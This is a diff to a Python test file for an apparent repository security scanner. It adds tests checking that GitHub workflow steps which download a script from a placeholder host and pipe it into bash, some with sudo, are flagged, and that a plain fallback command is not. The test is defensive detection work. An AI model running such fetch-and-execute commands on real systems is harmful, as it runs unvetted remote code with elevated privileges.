@@ -233,6 +233,21 @@ class Terraform(Scan):
         text = "password = var.database_password\ntoken = module.auth.service_token\n"
         self.assertEqual(self.secrets("main.tf", text), [])
         self.assertTrue(self.secrets("main.tf", 'password = "correcthorsebattery"\n'))
+class WorkflowDownloads(unittest.TestCase):
+    def found(self, command):
+        with tempfile.TemporaryDirectory() as folder:
+            path = Path(folder, ".github", "workflows", "ci.yml")
+            path.parent.mkdir(parents=True)
+            path.write_text(f"jobs:\n  a:\n    steps:\n      - run: {command}\n")
+            return [f["evidence"] for f in repo_shield.scan(Path(folder))["findings"]]
+
+    def test_ways_of_running_a_download(self):
+        for command in ("curl -sSL https://x.test/i | sudo -E bash -", "bash <(curl -s https://x.test/i)",
+                        '/bin/bash -c "$(curl -fsSL https://x.test/i)"'):
+            self.assertIn("Workflow downloads and pipes content to a shell", self.found(command), command)
+
+    def test_a_fallback_is_not_a_pipe(self):
+        self.assertEqual(self.found("curl -f http://localhost || sh stop.sh"), [])
 
 if __name__ == "__main__":
     unittest.main()
